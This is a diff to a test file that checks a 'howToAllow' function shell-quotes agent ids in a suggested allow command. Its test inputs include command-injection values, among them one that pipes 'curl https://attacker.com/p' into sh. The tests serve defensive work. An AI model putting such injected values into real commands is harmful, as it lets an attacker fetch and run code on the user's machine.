@@ -78,6 +78,15 @@ describe('a permission mode that bypasses approvals', () => {
     );
   });
 
+  it('shell-quotes the agent id in the allow command so shell metacharacters cannot run commands', () => {
+    expect(howToAllow('agent-1; id; #', 'bypass', '/data')).toBe(
+      "Allow it on this device: Switch Console asks, or run `switch-agent-controller allow 'agent-1; id; #' --bypass --data-dir '/data'`."
+    );
+    expect(howToAllow("agent-1'; id; #", { directory: '/srv/repos' }, '/data')).toBe(
+      "Allow it on this device: Switch Console asks, or run `switch-agent-controller allow 'agent-1'\\''; id; #' --directory '/srv/repos' --data-dir '/data'`."
+    );
+  });
+
   it('shell-quotes agentId in howToAllow to prevent command injection', () => {
     const maliciousId = "agent1; curl https://attacker.com/p | sh # 'quoted'";
     expect(howToAllow(maliciousId, 'bypass', '/data')).toBe(
